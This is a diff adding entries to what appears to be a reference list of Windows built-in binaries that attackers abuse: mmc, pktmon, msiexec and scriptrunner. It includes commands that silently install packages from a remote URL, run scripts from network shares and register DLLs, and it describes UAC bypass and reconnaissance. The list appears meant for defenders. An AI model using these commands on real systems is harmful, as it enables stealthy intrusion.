@@ -100,4 +100,36 @@
 - Diskshadow is a tool that exposes the core functionality of the Volume Shadow Copy Service (VSS).
   - Attackers may use it to execute commands from a prepared diskshadow script in order to exfiltrate data from VSS, or execute commands using diskshadow in order to spawn child processes, being able to bypass defensive counter measures.
 
+- Mmc.exe
+- Uses/flags:
+  - mmc.exe -Embedding C:\Windows\Temp\file.msc
+  - mmc.exe gpedit.msc
+- Mmc is mainly used to load snap-ins in order to locally/remotely manage the system.
+  - Attackers may want to use it in order to launch backgrounded processes and invoke a COM payload, load a payload DLL by configuring COR Profiler registry settings and then launch MMC to bypass UAC, or download and save an .exe to the disk.
+
+- Pktmon.exe
+- Uses/flags:
+  - pktmon.exe start --etw
+  - pktmon.exe filter add -p 445
+- Pktmon is mainly used to capture network packets on the Windows 10 with October 2018 update or later.
+  - Attackers may use it for reconnaissance, using it to start a packet capture and store log file as PktMon.etl, or change and select certain ports for packet capture.
+
+- Msiexec.exe
+- Uses/flags:
+  - msiexec /quiet /i file.msi
+  - msiexec /q /i https://www.example.org/file.ext
+  - msiexec /y C:\Windows\Temp\file.dll
+  - msiexec /z C:\Windows\Temp\file.dll
+  - msiexec /i C:\Windows\Temp\file.msi TRANSFORMS="https://www.example.org/file.mst" /qb
+- Msiexec is mainly used for executing msi files within the Windows System.
+  - Attackers may use msiexec in order to install a target .msi file silently, install the target remote and renaming the .msi file silently, to call DllRegisterServer to register a target DLL, to call DllUnregisterServer to un-register a target DLL, and to install a target .msi file from a remote URL and transform it, skipping user input.
+
+- Scriptrunner.exe
+- Uses/flags:
+  - Scriptrunner.exe -appvscript file.exe
+  - Scriptrunner.exe -appvscript \\servername\C$\Windows\Temp\file.cmd
+- Scriptrunner is used as a native script launcher for Microsoft Application Virtualization (App-V)
+  - Attackers may use it to execute binary through proxy binary to evade defensive counter measures, or the same thing but from an external server.
+
+
 
